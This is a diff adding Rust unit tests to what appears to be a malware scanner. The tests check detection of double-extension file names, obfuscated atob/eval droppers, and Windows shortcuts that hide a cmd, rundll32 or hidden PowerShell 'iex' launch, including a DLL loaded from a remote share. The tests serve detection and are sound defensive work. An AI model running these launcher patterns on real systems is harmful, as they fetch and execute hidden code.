+        assert_eq!(rules(name_findings("Bao gia thang 12.pdf.js")), ["builtin.name_double_extension"]);
+    }
+
+    #[test]
+    fn a_wall_of_http_costs_little() {
+        let t = std::time::Instant::now();
+        script_findings("a.ps1", format!("iex curl http://{}", "http".repeat(200_000)).as_bytes());
+        installer_command(&format!("curl http://{}", "http".repeat(4_000_000)));
+        assert!(t.elapsed().as_secs() < 20, "{:?}", t.elapsed());
+    }
+
+    #[test]
+    fn bundled_web_code_is_not_a_dropper() {
+        let bundle = format!("!function(){{var a=atob('{}');eval(a)}}();", "QUJD".repeat(300));
+        assert!(script_findings("bundle.js", bundle.as_bytes()).is_empty());
+        let wsh = format!("var w=WScript;var a=atob('{}');eval(a)", "QUJD".repeat(300));
+        assert_eq!(rules(script_findings("a.js", wsh.as_bytes())), ["builtin.script_obfuscated_run"]);
+    }
+
+    #[test]
+    fn shortcuts_that_hide_their_target() {
+        let found = |b: &[u8]| rules(lnk_findings(b));
+        // Another program asked to start cmd, and a library on a share.
+        assert_eq!(found(&lnk(0x28, "..\\Windows\\System32\\pcalua.exe", "-a cmd.exe /c a.bat")), ["builtin.lnk_runs_script"]);
+        assert_eq!(found(&lnk(0x28, "..\\Windows\\System32\\rundll32.exe", "\\\\203.0.113.9\\a\\b.dll,Start")), ["builtin.lnk_runs_script"]);
+        for ok in ["printui.dll,PrintUIEntry /in /n \"\\\\server\\HP LaserJet\"", "/c start \\\\server\\ketoan\\app.exe"] {
+            let host = if ok.starts_with("printui") { "rundll32.exe" } else { "cmd.exe" };
+            assert!(found(&lnk(0x28, &format!("..\\Windows\\System32\\{host}"), ok)).is_empty(), "{ok}");
+        }
+        assert!(found(&lnk(0x28, "..\\Office\\EXCEL.EXE", "\\\\server\\ke toan\\2026.xlsx")).is_empty());
+        // The target only in the environment block.
+        let mut b = lnk(0x28, "", "-w hidden -c \"iex x\"");
+        b.extend(0x314u32.to_le_bytes());
+        b.extend(0xA000_0001u32.to_le_bytes());
+        b.extend([0u8; 260]);
+        let mut wide: Vec<u8> = "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe".encode_utf16().flat_map(u16::to_le_bytes).collect();
+        wide.resize(520, 0);
+        b.extend(wide);
+        b.extend([0u8; 4]);
+        assert!(parse_lnk(&b).unwrap().target.contains("powershell.exe"));
+        assert_eq!(found(&b), ["builtin.lnk_runs_script"]);
     }
 
     #[test]
